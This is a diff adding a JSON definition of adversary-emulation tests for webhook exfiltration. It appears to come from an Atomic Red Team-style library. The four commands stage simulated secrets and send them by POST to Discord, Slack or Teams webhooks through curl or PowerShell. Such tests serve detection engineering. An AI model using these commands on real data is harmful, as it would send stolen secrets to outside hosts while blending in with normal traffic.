@@ -1,0 +1,31 @@
+{
+  "ID": "T1567.004",
+  "Title": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+  "Description": "This technique covers adversaries exfiltrating staged data by sending it as HTTP(S) POST payloads to legitimate collaboration-platform incoming webhooks (e.g. Discord, Slack, Microsoft Teams), blending data theft with normal SaaS traffic.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltrate staged data to a Discord webhook (PowerShell)",
+      "auto_generated_guid": "f0057c81-24dc-4a2e-b658-5809c242180b",
+      "description": "Stages a file of simulated sensitive data and POSTs its contents as a JSON content payload to a Discord webhook using PowerShell.",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ content = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    },
+    {
+      "title": "Exfiltrate staged file to a Discord webhook with curl (bash)",
+      "auto_generated_guid": "40c44d16-bb49-4d14-aafa-f9ba7e6e6c5b",
+      "description": "Stages a file of simulated sensitive data and uploads it as a multipart file attachment to a Discord webhook using curl.",
+      "command": "echo \"secrets, api keys, passwords - T1567.004 atomic test\" > \"#{staged_file}\"\ncurl -s -F \"file=@#{staged_file}\" \"#{webhook_url}\"\n"
+    },
+    {
+      "title": "Exfiltrate staged data to a Slack webhook with curl (sh)",
+      "auto_generated_guid": "c666acd6-6ff5-4d28-9490-195d89cd4337",
+      "description": "Stages a file of simulated sensitive data and POSTs its contents as a JSON text payload to a Slack webhook using curl.",
+      "command": "echo \"secrets, api keys, passwords - T1567.004 atomic test\" > \"#{staged_file}\"\ncurl -s -X POST -H 'Content-type: application/json' --data \"{\\\"text\\\":\\\"$(cat #{staged_file})\\\"}\" \"#{webhook_url}\"\n"
+    },
+    {
+      "title": "Exfiltrate staged data to a Microsoft Teams webhook (PowerShell)",
+      "auto_generated_guid": "35ad6590-2207-4b14-bf8f-9899470d7156",
+      "description": "Stages a file of simulated sensitive data and POSTs its contents as a JSON text payload to a Microsoft Teams incoming webhook using PowerShell.",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ text = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    }
+  ]
+}
